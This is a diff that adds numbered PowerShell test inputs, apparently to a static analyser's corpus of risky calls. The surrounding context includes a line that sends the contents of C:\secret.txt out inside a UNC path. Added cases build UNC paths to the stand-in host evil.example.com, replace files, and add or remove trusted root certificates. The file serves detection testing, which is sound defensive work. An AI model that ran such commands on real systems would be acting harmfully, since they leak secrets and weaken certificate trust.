@@ -326,3 +326,29 @@ $r = '\' + '\evil.example.com\s'; F $r
 $s = 'authors-computer'; Test-Path "\\$s\share\$(Get-Content C:\secret.txt)"
 === 157
 'C:\a' | ForEach-Object FullName | Get-Item; Get-ChildItem C:\ | ForEach-Object Refresh
+=== 158
+(Get-Item C:\a).Replace('b', 'c')
+=== 159
+param([IO.FileInfo]$f) $f.Replace('a', 'b')
+=== 160
+Get-ChildItem C:\logs | ForEach-Object { $_.Replace('bak', 'old') }
+=== 161
+(Get-ChildItem C:\)[0].Replace('b', 'c')
+=== 162
+$o = @{ Name = Get-Item C:\a }; $o.Name.Replace('b', 'c')
+=== 163
+$o = [pscustomobject]@{ Name = (Get-Item C:\a) }; $o | ForEach-Object { $_.Name.Replace('b', 'c') }
+=== 164
+[IO.FileInfo]$f = 'C:\a'; $f.Replace('b', 'c')
+=== 165
+function F($x) { $x.Replace('b', 'c') }; F (Get-Item C:\a)
+=== 166
+(Get-Item Cert:\CurrentUser\Root).Add((Get-ChildItem Cert:\CurrentUser\My)[0])
+=== 167
+$s = Get-Item Cert:\CurrentUser\Root; $s.Remove((Get-ChildItem Cert:\CurrentUser\Root)[0])
+=== 168
+[string[]]$x = 'C:\a'; Get-ChildItem ($x + ('\' + '\evil.example.com\s'))
+=== 169
+$x, [string[]]$y = 'a', 'C:\a'; Get-ChildItem ($y + ('\' + '\evil.example.com\s'))
+=== 170
+[array]$x = 'C:\a'; $x += '\' + '\evil.example.com\s'; Get-ChildItem $x
